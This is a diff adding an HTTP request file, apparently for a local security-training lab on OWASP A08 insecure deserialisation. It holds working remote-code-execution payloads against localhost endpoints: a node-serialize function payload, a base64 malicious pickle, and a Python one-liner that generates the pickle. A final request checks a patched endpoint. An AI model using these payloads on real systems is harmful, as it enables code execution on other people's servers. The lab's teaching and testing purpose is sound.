@@ -1,0 +1,25 @@
+### A08 — Software & Data Integrity Failures
+### Insecure deserialisation -> RCE on both stacks.
+
+### Node — node-serialize style payload. The _$$ND_FUNC$$_ marker is evaluated.
+POST http://127.0.0.1:3000/a08/restore HTTP/1.1
+Host: 127.0.0.1:3000
+Content-Type: application/json
+
+{"state":"{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').execSync('id > /tmp/pwned-node');return 'pwned';}()\"}"}
+
+### Python — pickle.loads RCE. Payload is base64 of a malicious pickle.
+### Generate fresh:
+###   python3 -c "import pickle, os, base64; print(base64.b64encode(pickle.dumps(type('x',(),{'__reduce__':lambda s:(os.system,('id > /tmp/pwned-py',))})())).decode())"
+POST http://127.0.0.1:5000/a08/restore HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+
+state=gASVNgAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjBNpZCA+IC90bXAvcHduZWQtcHmUhZRSlC4=
+
+### Patched — strict JSON schema rejects functions / pickles
+POST http://127.0.0.1:3000/a08/patched/restore HTTP/1.1
+Host: 127.0.0.1:3000
+Content-Type: application/json
+
+{"state":"{\"rce\":\"_$$ND_FUNC$$_function(){return 1;}()\"}"}
